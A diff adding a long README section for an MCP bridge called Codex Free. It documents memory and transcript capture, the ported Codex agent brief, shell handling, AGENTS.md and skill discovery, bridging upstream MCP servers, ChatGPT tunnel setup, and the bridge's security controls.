+- Save a handoff with `remember({"handoff":"Objective, verified results, unresolved work, and the next step."})`. In a new chat, select the same project if needed, then call `get_agent_brief` or `recall`.
+- Keep durable findings in `remember` with `scope: "archive"`. Use `scope: "checkpoints"` when separate tasks need revision history or frozen evidence.
+- Search saved project evidence with `recall({"scope":"context","goal":"Continue renderer ABI","include_working":true,"include_history":true})`. Add `include_transcripts: true` when the project has conversation history you want to search.
+
+The [context and memory reference](docs/CONTEXT_AND_MEMORY.md) covers working-memory limits, revision checks, archive APIs, and lossless paging.
+
+<a name="opt-in-conversation-history-candidate-40"></a>
+### Opt-in conversation history
+
+Set `memory.transcriptsEnabled` to `true` for the project to enable its private local plaintext transcript archive. Use `recall` with `scope: "transcript"` to browse or search captured messages. The [transcript import and recall reference](docs/CONTEXT_AND_MEMORY.md#opt-in-conversation-history) covers source formats, limits, exact text recovery, and deletion.
+
+<a name="authorized-live-capture-candidate-41"></a>
+### Authorized live capture
+
+- <a name="automatic-capture-from-an-enabled-chatgpt-web-tab"></a> **ChatGPT Web.** The [browser companion](packaging/chatgpt_capture/README.md) follows rendered messages in enabled tabs. It can also resume approved conversations or capture chats opened in an explicitly opted-in browser profile.
+- <a name="codex-lifecycle-hooks"></a> **Codex hooks.** [Install per-project hooks](docs/CONTEXT_AND_MEMORY.md#codex-lifecycle-hooks) to save supplied prompts and the last assistant response from supported lifecycle events.
+- <a name="codex-app-server-completed-item-adapter"></a> **Codex app-server.** A client that owns the app-server connection can [supply completed message items](docs/CONTEXT_AND_MEMORY.md#codex-app-server-completed-item-adapter).
+- <a name="selected-thread-history-reconciliation-candidate-42"></a> <a name="automatic-codex-capture-without-exports"></a> **Saved Codex threads.** Use [backfill](docs/CONTEXT_AND_MEMORY.md#selected-thread-history-reconciliation) or [follow](docs/CONTEXT_AND_MEMORY.md#automatic-codex-capture-without-exports) to archive supported visible text from authorized project threads.
+- **An application you control.** Supply its visible messages through the [sequenced capture stream](docs/CONTEXT_AND_MEMORY.md#authorized-live-capture).
+
+<a name="durable-history-synchronization-and-ranked-recovery-candidate-43"></a>
+<a name="on-device-meaning-search"></a>
+### Recover and search captured history
+
+The [transcript retrieval reference](docs/CONTEXT_AND_MEMORY.md#durable-history-synchronization-and-ranked-recovery) describes exact lookup, resumable synchronization, and lexical ranking. Use [local semantic or hybrid recall](docs/CONTEXT_AND_MEMORY.md#on-device-meaning-search) for supported paraphrase search. All tools work within the available archive and a bounded output budget.
+
+<a name="bulk-historical-export-recovery"></a>
+<a name="durable-source-queue-candidate-44"></a>
+<a name="native-text-conversation-client-candidate-45"></a>
+### Other conversation sources
+
+The reference also covers [bulk export import](docs/CONTEXT_AND_MEMORY.md#bulk-historical-export-recovery), a [durable queue](docs/CONTEXT_AND_MEMORY.md#durable-source-queue) for applications you control, and an [optional text client](docs/CONTEXT_AND_MEMORY.md#native-text-conversation-client) that uses the OpenAI Responses API.
+
+## Acting as a Codex agent
+
+A tool list says what a model *can* do; it says nothing about how a careful engineer uses it. Codex closes that gap with a system prompt, and so does this bridge — the behavioural half of `codex-rs/core/gpt-5.2-codex_prompt.md` is ported into the server's `instructions`.
+
+That brief is what stops the client rewriting a file it never read, reverting your uncommitted work, reaching for `git reset --hard`, or making a one-step plan. It carries Codex's editing constraints (ASCII by default, comments only where they earn their place, `apply_patch` over rewrites, and the dirty-worktree rules in full), its planning rules, its code-review posture, and its habit of reporting back concisely without pasting files you already have on disk.
+
+The `initialize` response layers Codex's four in Codex's own order, each outranking the one above it, plus one Codex has no need for:
+
+1. **The agent brief** — how to behave.
+2. **The environment** — OS, shell, work directory, command policy.
+3. **Saved state** — the plan and notes left by earlier work, when there are any. See [Context and memory](#context-and-memory).
+4. **The skill catalogue** — what this project and this user already know how to do, when any is installed. See [Skills](#skills).
+5. **`AGENTS.md`** — the project speaking for itself, behind the `--- project-doc ---` marker.
+
+Three parts of Codex's prompt are deliberately dropped. Its `rg` preference is redundant here, since `grep` and `glob` are tools that behave the same on every OS. Its final-answer style rules and clickable file-reference syntax both exist to drive a terminal renderer, and an MCP client renders markdown — importing them would produce CLI-flavoured output in a chat window. What those sections were *for* — brevity, not dumping files, relaying output the user cannot see — is kept.
+
+### Starting a chat
+
+`instructions` is the proper channel, but no client is obliged to show it to its model, and ChatGPT Web is not reliable about it. `get_agent_brief` returns the identical string, so one line is enough to onboard a conversation:
+
+```
+Call get_agent_brief and follow it for the rest of this chat.
+
+Task: <what you want done>
+```
+
+Everything else — the shell you're on, the allowlist, your repo's `AGENTS.md` — arrives with that one call. If a chat starts drifting back into generic-assistant behaviour, asking for the brief again re-anchors it.
+
+For a new chat in multi-project mode with an exact path, select before requesting the brief:
+
+```
+Call set_project_root with path "my-project", then call get_agent_brief and follow it for the rest of this chat.
+
+Task: <what you want done>
+```
+
+The path may be relative to the configured access root or absolute, but its canonical target must be an existing directory inside that root. The binding belongs to the ChatGPT conversation, not to the current HTTP/MCP transport, so simultaneous chats may select different projects and later turns recover their respective project roots after reconnects or server restarts. A conversation cannot switch roots after binding; start another chat for another project. Calling `set_project_root` again with the same canonical path is harmless.
+
+An exact GitHub repository, branch, pull-request, or commit URL uses the same tool and clones only when no matching checkout exists:
+
+```
+Call set_project_root with path "https://github.com/owner/repository", then call get_agent_brief and follow it for the rest of this chat.
+
+Task: <what you want done>
+```
+
+To enter an exact branch, PR, or commit instead of the repository's default
+checkout, pass the corresponding GitHub page URL unchanged, for example
+`https://github.com/owner/repository/tree/split_db` or
+`https://github.com/owner/repository/pull/886`. Commit URLs use the full object ID,
+for example `https://github.com/owner/repository/commit/c8cae44bf004a6ac6bfc267c5dfe503d57652103`.
+
+When the task names a project by intent rather than an exact path, let the agent search first:
+
+```
+Call list_projects with a query derived from the task. If exactly one candidate is unambiguous, pass its selector to set_project_root; otherwise ask me which project I mean. Then call get_agent_brief and follow it for the rest of this chat.
+
+Task: <what you want done>
+```
+
+On a later turn in an already-bound chat, the path does not need to be repeated:
+
+```
+Call get_agent_brief and follow it for the rest of this task.
+
+Task: <what you want done>
+```
+
+Only project identity is conversation-persistent. A live `exec_command` process and its numeric `session_id` remain tied to the current MCP transport and are deliberately discarded when that transport closes; stale process handles are not resurrected on a later follow-up.
+
+## Shells and the host
+
+Windows, macOS and Linux are all supported natively; there is no WSL or POSIX-emulation layer in between. Which shell runs is decided by name, not by host platform, the same way Codex's `Shell::derive_exec_args` does it:
+
+| Shell | Invoked as |
+|-------|------------|
+| `sh`, `bash`, `zsh`, anything else | `<shell> -c "<cmd>"` |
+| `powershell`, `pwsh` | `<shell> -NoProfile -Command "<cmd>"` |
+| `cmd` | `cmd /c "<cmd>"` |
+
+The default comes from `$SHELL` on every platform, so starting the server from Git Bash on Windows gets bash — with real `ls -la`, pipes and `$VAR` — rather than PowerShell. Set `exec.defaultShell` to override, or pass `shell` on an individual `exec_command` call.
+
+Two Windows-specific details are handled: `powershell -Command` collapses every non-zero child exit code to `1`, so commands are wrapped to re-raise `$LASTEXITCODE`; and `exec_command`'s description gains Codex's PowerShell rules (`-LiteralPath` over `-Path`, `-WindowStyle Hidden`) when the server runs there.
+
+Because the resolved shell decides what a command should even look like, it is published three ways — a client only has to read one of them:
+
+- **`instructions`** in the `initialize` response, as the Environment section of the [agent brief](#acting-as-a-codex-agent).
+- **`exec_command`'s description**, which names the actual shell binary and its syntax family.
+- **`get_environment`**, for clients that read neither.
+
+## AGENTS.md
+
+A project's `AGENTS.md` is how it tells an agent its own conventions — which test command to run, which files not to touch, how commits should look. Codex reads it before the first turn; so does this bridge, using the same algorithm as `codex-rs/core/src/agents_md.rs`.
+
+In single-project mode, discovery walks up from `--work-dir` to the nearest directory holding a **root marker** (`.git` by default), then collects **one doc per directory on the way back down**, so a monorepo's root conventions arrive before the ones belonging to the subdirectory you pointed the server at. In multi-project mode the selected directory is treated as the exact project root and discovery never reads an access-root parent, preventing instructions from one sibling project or the common parent from leaking into another session. In each directory considered, `AGENTS.override.md` wins over `AGENTS.md`, which wins over anything in `projectDoc.fallbackFilenames`. The files are concatenated outermost-first under a **shared 32 KiB budget**, counted in bytes rather than characters; a file that runs past what is left is cut there and reported as truncated, and whitespace-only files are skipped without spending any of it. If no marker is found anywhere above in single-project mode, only the work directory itself is checked.
+
+Like the environment, the result is published more than one way:
+
+- **`instructions`** carries the doc inline, behind Codex's own `--- project-doc ---` separator. Everything past that marker is the project speaking, and it outranks the [agent brief](#acting-as-a-codex-agent) above it.
+- **`get_project_doc`** returns the identical text for clients that never read `instructions`, along with the absolute path of every file it came from and whether each was truncated.
+
+Instructions are built per MCP session, so editing `AGENTS.md` takes effect on the next connection without restarting the server.
+
+## Skills
+
+`AGENTS.md` says what is true of the project always. A **skill** says how to do one recurring task well — cut a release, review a PR the way this team reviews PRs, debug the flaky suite — and is only read when that task comes up. Codex has had them since its extension crate landed; Codex Free ports the format and the discovery, from `codex-rs/ext/skills` and `codex-rs/skills`.
+
+A skill is a directory holding a `SKILL.md` whose YAML frontmatter names it and says when it applies:
+
+```
+.agents/skills/
+└── release/
+    ├── SKILL.md
+    ├── references/versioning.md
+    └── scripts/tag.sh
+```
+
+```markdown
+---
+name: release
+description: Cut and publish a release of this project
+---
+
+1. Check `cargo test` and `cargo clippy` are clean.
+2. Bump the version in `Cargo.toml`.
+3. Run `scripts/tag.sh`; see `references/versioning.md` for what the tag must look like.
+```
+
+`description` is required — it is the only thing the model sees before deciding whether the skill is worth reading. `name` defaults to the directory name. `metadata.short-description` is optional. A skill whose frontmatter cannot be used is reported by `skills_list` rather than silently dropped, because the author meant it to be there.
+
+**Where they are found**, in precedence order:
+
+| Scope | Directories |
+|-------|-------------|
+| `repo` | `.agents/skills`, `.codex/skills` and `.claude/skills`, in every directory from the project root down to the active work directory; in multi-project mode the selected directory is the exact project root |
+| `user` | `~/.agents/skills`, `~/.codex/skills` and `~/.claude/skills`, or whatever `skills.dirs` names instead |
+| `plugin` | Installed **Claude Code plugin** skills under `~/.claude/plugins/cache/<marketplace>/<plugin>/<version>/skills/*` |
+
+Repo skills come first, so a project decides how a name behaves inside it; a personal skill of the same name is shadowed and `skills_list` says so rather than merging the two.
+
+**Claude Code plugins.** Codex Free also discovers skills bundled with your installed Claude Code plugins, namespaced `<plugin>:<skill>` (e.g. `idasql:decompiler`) so they never collide with your own. The highest installed version of each plugin is used. Turn this off with `"skills": { "includePlugins": false }`. Setting `skills.dirs` overrides the standalone roots and, by default, disables plugin discovery too — set `includePlugins: true` alongside `dirs` to keep it.
+
+**What the model sees.** The catalogue — a name and a description per skill — goes into the project-aware brief under a `## Skills` heading. In single-project mode that is available at initialization; in multi-project mode it arrives from `get_agent_brief` after selection. Bodies are not loaded: `skills_read` fetches one only once a skill has actually been chosen. That is the progressive disclosure that makes a large library affordable on a small context window. The section is omitted entirely when nothing is installed.
+
+**Reaching the rest of a package.** Reference files, scripts and assets are read with `skills_read` and the skill's name, passing the file's path as `resource`. `read_file` will not do: it is confined to the active project root, and user- and plugin-scope skills live in your home directory. Paths inside a skill are relative to the skill's own directory, and a `resource` that tries to leave it is rejected — so the only thing this opens up is the inside of a skill you or the project deliberately installed. Reading a `SKILL.md` lists the package's other files, since the model cannot glob a directory it cannot see.
+
+Discovery runs per MCP session, so adding a skill takes effect on the next connection without restarting the server. Set `skills.enabled` to `false` to turn the whole thing off.
+
+## Bridging other MCP servers
+
+Codex Free can also act as an **MCP aggregator**: it connects to local stdio or remote Streamable HTTP MCP servers as a client and materializes their complete paginated `tools/list` catalogues at startup. Catalogue ownership and model exposure are separate. A server can keep its transitive tools private behind a fixed progressive-disclosure surface, expose each tool directly, or use the older one-tool gateway.
+
+### Exposure modes and defaults
+
+| `mode` | Default provenance | Downstream exposure |
+|--------|--------------------|---------------------|
+| `"catalog"` | Servers automatically imported from Codex `config.toml` or the Codex CLI/plugin catalogue | The complete filtered catalogue stays private. All catalog-mode sources share four fixed tools: `mcp_list_sources`, `mcp_search_tools`, `mcp_get_tool`, and `mcp_call_tool` |
+| `"direct"` | A standalone entry declared only in `codex.config.json.mcpServers` | Every selected upstream tool becomes `<server>__<tool>`, preserving the historical bridge behavior |
+| `"gateway"` | Never implicit; explicit compatibility opt-in only | The server becomes one `{ function, arguments }` dispatcher plus a generated skill containing every function schema |
+
+The default is based on **provenance**, not a brittle tool-count threshold. Automatically imported Codex/plugin servers use catalog mode even when they expose only a few tools. Standalone explicit entries remain direct by default for backward compatibility. An explicit entry that overlays an imported server inherits that imported provenance; set `mode` in the overlay to choose another exposure deliberately.
+
+To restore the pre-catalog behavior for an imported server:
+
+```json
+{
+  "mcpServers": {
+    "idasql": { "mode": "direct" }
+  }
+}
+```
+
+To keep a standalone explicit server out of the connector capability catalogue:
+
+```json
+{
+  "mcpServers": {
+    "remote-docs": {
+      "url": "https://mcp.example.com/mcp",
+      "mode": "catalog"
+    }
+  }
+}
+```
+
+`tools` and `disabledTools` are applied to raw upstream tool names before any mode is materialized. The fixed catalog tools and every direct/gateway proxy are project-independent: they remain callable before project selection in multi-project mode, subject to any configured conversation-authorization gate.
+
+### Automatic discovery from Codex
+
+Codex Free always has a standalone fallback: it reads `$CODEX_HOME/config.toml` when `CODEX_HOME` is set, otherwise `~/.codex/config.toml`. The file is read only; Codex Free never rewrites it. This direct parser imports user-configured MCP servers without requiring a `codex` executable. MCP-server import intentionally does not reproduce Codex's project-local configuration layers or use project trust decisions; [project catalogue discovery](#project-catalogue-semantics) is a separate consumer of the same user-level file.
+
+For each `[mcp_servers.<name>]` entry, Codex Free imports the fields it can preserve:
+
+- `command`, `args`, `env` and `cwd` for local stdio launch;
+- local `env_vars`, resolved from Codex Free's process environment;
+- `url` for Streamable HTTP;
+- `bearer_token_env_var`, `http_headers`, and `env_http_headers` for HTTP authentication and request headers;
+- `startup_timeout_sec` (or legacy `startup_timeout_ms`) and `tool_timeout_sec`;
+- `enabled = false` as a disabled upstream;
+- `enabled_tools` as an allow-list and `disabled_tools` as a deny-list applied afterwards.
+
+By default, Codex Free also tries `codex mcp list --json`. Servers present in Codex's effective catalogue but absent from `config.toml` are fetched with `codex mcp get <name> --json` so plugin-provided enablement and tool allow/deny lists are preserved. The executable is selected from `codexMcp.cliPath`, then `CODEX_CLI_PATH`, then `codex` on `PATH`. Each invocation is bounded to 30 seconds and 4 MiB of stdout, and its JSON is parsed in memory without logging literal environment values. Both directly parsed and CLI/plugin imports carry imported provenance and therefore default to catalog exposure.
+
+When the CLI is missing, fails, times out, or returns incompatible JSON, normal startup continues with the direct `config.toml` result and prints a warning that plugin-provided MCP servers may be missing. Pass `--codex-cli` to make successful CLI discovery mandatory instead; the same condition then becomes a startup error. Set `"codexMcp": { "useCli": false }` to suppress CLI invocation while retaining direct config parsing.
+
+Non-local execution environments remain unsupported: Codex Free itself opens the HTTP connection and cannot delegate header resolution or stdio launch into a Codex executor. `http_headers_helper` is also unsupported. Other Codex-only fields are ignored explicitly: the startup report names those fields, but never prints header values, environment values, or bearer tokens. A missing or unreadable Codex config does not prevent CLI-discovered or explicitly declared `codex.config.json` servers from loading.
+
+Disable discovery while retaining explicit upstreams with:
+
+```json
+{
+  "codexMcp": { "enabled": false },
+  "mcpServers": {}
+}
+```
+
+To keep direct Codex config import but never start the Codex CLI:
+
+```json
+{
+  "codexMcp": { "enabled": true, "useCli": false }
+}
+```
+
+### Explicit servers and overrides
+
+The `mcpServers` map in `codex.config.json` remains supported. A local entry is a stdio command that Codex Free launches and drives over stdin/stdout. Because this entry is standalone and has no `mode`, it uses direct exposure:
+
+```json
+{
+  "mcpServers": {
+    "idasql": {
+      "command": "idasql-mcp",
+      "args": ["--stdio"],
+      "env": { "IDA_PATH": "C:/Program Files/IDA" }
+    }
+  }
+}
+```
+
+A remote entry uses MCP Streamable HTTP. Secret values should come from environment variables rather than the JSON file:
+
+```json
+{
+  "mcpServers": {
+    "remote-docs": {
+      "url": "https://mcp.example.com/mcp",
+      "bearerTokenEnvVar": "REMOTE_MCP_TOKEN",
+      "httpHeaders": {
+        "X-Client": "codex-free"
+      },
+      "envHttpHeaders": {
+        "X-Tenant": "REMOTE_MCP_TENANT"
+      },
+      "startupTimeoutSec": 20,
+      "toolTimeoutSec": 60
+    }
+  }
+}
+```
+
+`bearerTokenEnvVar` is required to exist and be non-empty when configured. Missing or empty values referenced by `envHttpHeaders` are omitted, matching Codex. Environment-backed headers override a same-named static header. Do not configure both `bearerTokenEnvVar` and an `Authorization` entry in `httpHeaders`/`envHttpHeaders`.
+
+An explicit entry with the same name as an imported Codex server is a field-by-field overlay. That makes Codex-specific launch settings reusable while adding bridge-only settings without copying the command, arguments or environment:
+
+```json
+{
+  "mcpServers": {
+    "remote-exec": {
+      "mode": "gateway",
+      "tools": ["exec", "machine_list"]
+    }
+  }
+}
+```
+
+Set an empty array or object to replace an imported collection with an empty one. Explicit `command` and `url` fields replace the imported transport rather than producing a mixed configuration.
+
+At startup you'll see, e.g.:
+
+```
+Codex MCP config discovery: /home/user/.codex/config.toml
+  idasql -> imported from Codex config
+Codex CLI MCP discovery: codex
+  idalib -> imported from Codex CLI (not present in config.toml)
+Codex MCP overrides:
+  remote-exec -> imported fields overlaid by codex.config.json
+Tools loaded (32): 28 native + 4 upstream-facing MCP tools
+Upstream MCP servers:
+  idalib      -> catalog (66 private tool(s))
+  idasql      -> catalog (12 private tool(s))
+  remote-exec -> gateway (2 functions via `remote_exec`)
+```
+
+An upstream that fails to launch, connect, authenticate, or answer is skipped; it never blocks startup or the native tools. Every configured server is reported, so a bad path or failed handshake is not silent.
+
+### Catalog mode (default for automatic imports)
+
+Catalog mode is the closest architecture an MCP-only bridge can provide to Codex's deferred tool exposure. Codex Free still discovers and stores every filtered upstream definition internally, but downstream `tools/list` receives only a small fixed surface:
+
+| Tool | Contract |
+|------|----------|
+| `mcp_list_sources` | List or filter catalog-mode systems. Results include a unique model-facing source ID, the raw configured server name, provenance, transport, tool count, upstream implementation metadata, and initialization instructions when supplied |
+| `mcp_search_tools` | BM25-ranked full-text search over source/server metadata, model-facing and raw tool names, title, description, and recursively useful input/output-schema property names, descriptions, required names, and enum values. It can be restricted to one source ID |
+| `mcp_get_tool` | Return one exact upstream tool definition, including its separate model-facing ID and raw name, title, description, input/output schemas, annotations, icons, and `_meta` |
+| `mcp_call_tool` | Invoke the selected source/tool ID with an `arguments` object. Dispatch resolves the original server and raw tool name exactly |
+
+A typical agent flow is `mcp_list_sources` once when it needs to learn the available systems, `mcp_search_tools` with task-specific terminology, `mcp_get_tool` for the selected match when its exact schema or side-effect metadata matters, then `mcp_call_tool`. Search returns compact summaries rather than every schema, so a 66-tool IDA server still contributes only these four fixed connector capabilities.
+
+Model-facing IDs are sanitized and collision-disambiguated independently from raw names. The raw server/tool strings are never reconstructed from those IDs; dispatch uses the stored originals. This matters for names such as `rename-function` and `rename_function`, which can normalize to the same identifier but remain distinct upstream calls.
+
+Forwarded calls preserve upstream text blocks, images, structured content, the tool-error flag, and result `_meta`. Configured tool timeouts use RMCP cancellable requests, and cancellation of the downstream ChatGPT/MCP request is forwarded upstream. Unsupported content-block variants are retained through the existing JSON-text fallback rather than discarded.
+
+The generic dispatcher cannot reproduce the selected upstream tool's host-level approval semantics in ChatGPT because its downstream annotations are fixed before `source` and `tool` are known. `mcp_call_tool` therefore advertises conservative potentially-destructive/open-world hints. The agent can inspect the selected tool's exact annotations through `mcp_get_tool`, but the connector host still approves the generic dispatcher as one capability. Use direct mode when per-tool connector annotations and approval boundaries are required.
+
+The private catalogue is a startup snapshot. Dynamic upstream `tools/list_changed` notifications are not projected into the fixed surface; restart Codex Free to rematerialize a changed catalogue.
+
+### Direct mode
+
+With `"mode": "direct"`, each upstream tool becomes a `BridgedTool` named `<server>__<tool>` (sanitized to `[A-Za-z0-9_]`, so `remote-exec` becomes `remote_exec__exec`). Calls use the tool's stored **raw upstream name**, not the downstream identifier. Input/output schemas, title, annotations, icons, and `_meta` are preserved in downstream `tools/list`; text, images, structured content, error state, and result metadata pass through on calls. A downstream name colliding with a native or previously registered tool is skipped with a warning.
+
+Direct mode is the strongest compatibility option, but it intentionally places every selected schema in the connector capability catalogue. Use `tools`/`disabledTools` to curate it when full exposure is unnecessary.
+
+### Gateway mode
+
+**`mode: "gateway"`** retains the earlier compact compatibility mechanism: a whole server becomes one dispatcher tool plus a generated skill.
+
+```json
+{
+  "mcpServers": {
+    "remote-exec": {
+      "mode": "gateway"
+    }
+  }
+}
+```
+
+When `remote-exec` was imported from Codex, that overlay is sufficient; include its launch fields when it exists only in `codex.config.json`. Gateway mode registers one sanitized tool named `remote_exec` taking `{ "function": "<name>", "arguments": { ... } }`, and generates a skill (`skills_read name="remote-exec"`) documenting every raw function and argument schema. An 84-tool server therefore shows up as one tool plus one skill. This mode does not provide ranked search, exact per-tool metadata retrieval, or per-tool connector approval semantics; catalog mode is the preferred compact architecture for new configurations.
+
+### Common transport and filtering behavior
+
+- `disabled: true` keeps an entry configured but skips it (reported as `-> disabled`).
+- `tools: ["exec", "machine_list", ...]` is an allow-list over raw upstream names.
+- `disabledTools: ["dangerous_write", ...]` removes tools after the allow-list.
+- `cwd` selects a stdio child process's working directory.
+- `startupTimeoutSec` bounds initialization plus complete paginated `tools/list`; the default is 20 seconds.
+- `toolTimeoutSec` bounds each forwarded call and sends MCP cancellation when the limit expires.
+- `type` is inferred: `command` means `"stdio"`, while `url` means Streamable HTTP. Explicit HTTP aliases `"http"`, `"streamable-http"`, and `"streamable_http"` are accepted.
+- Legacy SSE and WebSocket transports are rejected explicitly because current Codex supports stdio and Streamable HTTP, not those legacy protocols.
+
+OAuth authorization-code login and credential persistence are not implemented by this bridge. An OAuth-protected upstream must therefore be supplied a usable bearer token through `bearerTokenEnvVar` or an environment-backed `Authorization` header. Upstream MCP resources, resource templates, and prompts remain separate capability work: Codex Free's native exported-file resources are resolved locally, but resource links returned by a bridged server are not proxied through that server. Catalog mode reports upstream initialization instructions as source metadata, but does not inject them into Codex Free's own initialization instructions.
+
+If your server doesn't show up, **check the banner first** — the most common cause is a wrong `command` path.
+
+## Connecting to ChatGPT
+
+<a name="native-openai-tunnel-recommended"></a>
+### With the native OpenAI tunnel
+
+1. In ChatGPT, enable **Developer mode**.
+2. Configure `openaiTunnel`, export the referenced runtime key, and start Codex Free. Keep the process running for connector discovery and every tool call.
+3. In ChatGPT's connector/plugin settings, create a developer-mode connector with **Connection type: Tunnel**.
+4. Select the same tunnel ID that Codex Free reports as ready. Set **Authentication** to **None**.
+5. Set the connector's permissions to **Allow all actions** if you do not want per-call confirmations.
+6. Enable the connector in a new chat. Without conversation authorization, open with `Call get_agent_brief and follow it for the rest of this chat.` With `conversationAuthToken`, first supply the one-line `setup` instruction from [Optional per-conversation authorization](#optional-per-conversation-authorization); after authorization succeeds, follow its project-selection or `get_agent_brief` direction. In multi-project mode (`--multi-project`), call `set_project_root` first when an exact path or GitHub repository, branch, pull-request, or commit URL is known, or `list_projects` first when only the local project identity is known; later follow-ups in that same chat recover both authorization and the project binding from ChatGPT's conversation metadata.
+
+There is no server URL to enter in this mode. OpenAI routes the selected tunnel to the supervised client, which supplies Codex Free's generated per-process bearer on the local hop. The startup banner prints the runtime-only `/readyz` and `/metrics` URLs. It does not advertise an admin UI because `tunnel-client-runtime` deliberately omits that full-client surface.
+
+### With an externally managed tunnel
+
+1. Start Codex Free without `openaiTunnel` (add `--work-dir /path/to/projects --multi-project` for one connector shared across projects).
+2. Put an authenticated reverse proxy or tunnel in front of port `3000`.
+3. Create a URL-based developer connector/plugin whose server URL is the resulting HTTPS URL with `/mcp` appended.
+4. Configure the connector authentication supported by the client, and enforce access controls at the proxy/tunnel layer.
+
+For example, `ngrok http 3000` is sufficient for a disposable connectivity test, but an unprotected public URL is not an appropriate long-lived deployment. Use provider access policies, source restrictions, mTLS, OAuth, or another control appropriate to the deployment. The `--api-key` option is useful for MCP clients that can send a static bearer token; ChatGPT's connector authentication choices may not support that form directly.
+
+## Host allowlist
+
+Without `openaiTunnel`, `allowedHosts` is empty by default, which accepts any `Host` header so an externally managed proxy can present an arbitrary hostname. Set it to a list of hostnames to enable **DNS-rebinding protection**: only requests whose `Host` header matches are served.
+
+Native tunnel mode ignores `allowedHosts` and forces the accepted authorities to `127.0.0.1`, `localhost`, and `::1`. It also binds only `127.0.0.1` and removes the permissive CORS layer. These restrictions are part of the mode rather than optional hardening.
+
+## Security
+
+- **Path traversal prevention**: every filesystem tool — including `apply_patch` and `view_image` — resolves paths through a guard that rejects anything outside the active project root. In multi-project mode, both catalogue discovery and `set_project_root` canonicalize the configured access root and candidate directory, so `..` and symlinks cannot expose or bind a project outside the access root.
+- **Stable server-config authority**: the implicit config is user-scoped at `~/.codex-free/codex.config.json`, so changing the launch directory does not normally change command, MCP-server, network, tunnel, or worktree policy. `--config` and `CODEX_FREE_CONFIG` remain explicit overrides. The old `./codex.config.json` behavior is retained only as a warned compatibility fallback when no user config exists.
+- **Bounded GitHub cloning and target fetching**: URL-based project selection accepts only normalized HTTPS/SSH repository roots plus HTTPS branch, PR, and full commit URLs on `github.com`. It separates owner/repository identity from the exact checkout target, rejects embedded credentials, unsupported subpages, and non-GitHub/insecure transports, and disables interactive Git credential prompts. The configured clone directory is canonicalized inside the access root at startup and revalidated at use time. Resolution uses per-repository cross-process locks, bounded subprocess timeouts, private temporary clone destinations, remote verification, exact branch/PR refspecs or full commit object IDs, and collision refusal. Existing source checkouts are fetched without moving `HEAD`; a conversation already bound to another selection is rejected before the network/disk side effect.
+- **Host-authorized native-file ingress**: `import_host_file` accepts only ChatGPT's declared native-file object, rejects local source paths, constrains the download URL and every redirect hop to the configurable `artifactIngress.allowedHosts` allowlist (default `"*"`, which admits any public HTTPS host but never a loopback, private, link-local, unique-local, CGNAT, `localhost`, or metadata address), ignores ambient proxy credentials, and enforces whole-request, idle, size and concurrency limits. Its signed URL and file ID are never logged or returned: RMCP debug/trace payload logging is unconditionally suppressed even when `RUST_LOG` requests it. Destination publication uses a capability-confined directory handle, canonical-path and file-identity revalidation, a private partial file, SHA-256, and atomic no-overwrite linking so traversal, moved roots, symlink escapes, partial visibility and replacement races fail closed.
+- **Bounded native-file egress**: `export_host_file` accepts only a relative regular-file path inside the active project, opens it through a capability-confined directory handle, rejects traversal and symlink escapes, enforces `artifactEgress.maxFileBytes` before and during the read, and returns a SHA-256 receipt plus a standard MCP resource link. The link carries a random 256-bit opaque capability rather than a local path. Its immutable bytes live only in a process-wide memory cache bounded by `maxCachedBytes`, `maxReferences` and `referenceTtlMs`; expired and evicted references fail closed, and audit output records only the number of resource links, never their URIs or filenames.
+- **One bounded exception in single-project mode**: [AGENTS.md](#agentsmd) discovery may read above `--work-dir`, up to the nearest `.git`. It is read-only, opens only `AGENTS.override.md`, `AGENTS.md` and any `projectDoc.fallbackFilenames`, and `get_project_doc` reports the absolute path of every file it used. Set `projectDoc.maxBytes` to `0` to switch it off, or `projectDoc.rootMarkers` to `[]` to keep the search inside the work directory. Multi-project mode does not perform this upward walk; its selected directory is the exact project root.
+- **Namespaced review state inside Git**: ChatGPT review checkpoints are exactly two refs per conversation/project pair under `refs/codex-free/review/`. Synthetic snapshots contain only the selected project path, are built through a temporary index, and never modify the real index or working tree. Generic MCP-client checkpoints are in memory only. The namespace grows with the number of distinct persistent conversation/project pairs; the review section documents inspection and manual removal.
+- **Bounded state writes outside the work directory**: `remember` and `update_plan` write `memory.json` under `~/.codex-free/projects/`. Multi-project mode also writes one small project-binding record under `~/.codex-free/conversation-projects/` for each ChatGPT conversation and access root. Per-conversation authorization writes a small marker under `~/.codex-free/conversation-authorizations/`. Binding and authorization filenames are derived from a hash of `openai/session`; the raw identifier is not stored. Authorization namespaces include a one-way digest of the canonical work directory and configured token, while marker contents store only the grant. Set `memory.enabled` to `false` to disable plans and notes; delete the corresponding state directory to forget bindings or authorizations. See [Context and memory](#context-and-memory).
+- **Bounded reads outside the work directory**: [skills](#skills) may live in `~/.agents/skills`, `~/.codex/skills`, `~/.claude/skills` or an installed Claude Code plugin. `skills_read` opens files there, but only inside a skill package that already exists — the `resource` path is checked against the skill's own directory, so it cannot walk out into the rest of your home directory. `skills_list` reports the absolute path of every skill it found. Set `skills.enabled` to `false` to switch it off, or `skills.dirs` to point the user scope somewhere you choose.
+- **Read-only Codex configuration discovery**: MCP import and the project catalogue read the user-level Codex `config.toml` without rewriting it. Project discovery inspects only the top-level `projects` table, does not read candidate project contents, and suppresses rejected absolute paths from MCP output. Set `projectCatalog.codexConfig.enabled` to `false` to disable that provider. Native Codex trust does not override the Codex Free access-root boundary.
+- **Command allowlist**: `run_command` only runs binaries listed in `allowedCommands`; everything else is rejected. `exec_command` checks the same list plus `exec.extraAllowedCommands`, at every command position in the string.
+- **Bridged servers carry delegated authority**: an explicit `mcpServers` entry or an automatically imported Codex MCP—including one contributed by a Codex plugin—can receive model-directed calls. A stdio upstream launches a real process that runs as your OS user; a Streamable HTTP upstream receives calls plus its configured bearer token and HTTP headers. Catalog mode reduces connector-schema exposure, not runtime authority: `mcp_call_tool` can still dispatch any filtered catalogue entry. Only bridge servers you trust, use `tools`/`disabledTools` to narrow callable operations, prefer catalog mode to keep transitive schemas private, keep secrets in `bearerTokenEnvVar`/`envHttpHeaders` rather than static JSON, set `codexMcp.useCli` to `false` to exclude plugin-only discovery, or set `codexMcp.enabled` to `false` to disable all automatic Codex import. Launch, connection, authentication, and handshake failures are reported rather than silently ignored.
+- **Native OpenAI tunnel is outbound-only**: Codex Free binds its MCP listener to loopback and supervises OpenAI's official runtime-only tunnel client. Startup fails unless the runtime reports `/readyz` and completes a control-plane poll. Failure of either process stops the other, and HTTP shutdown has a bounded grace period before remaining connections are aborted.
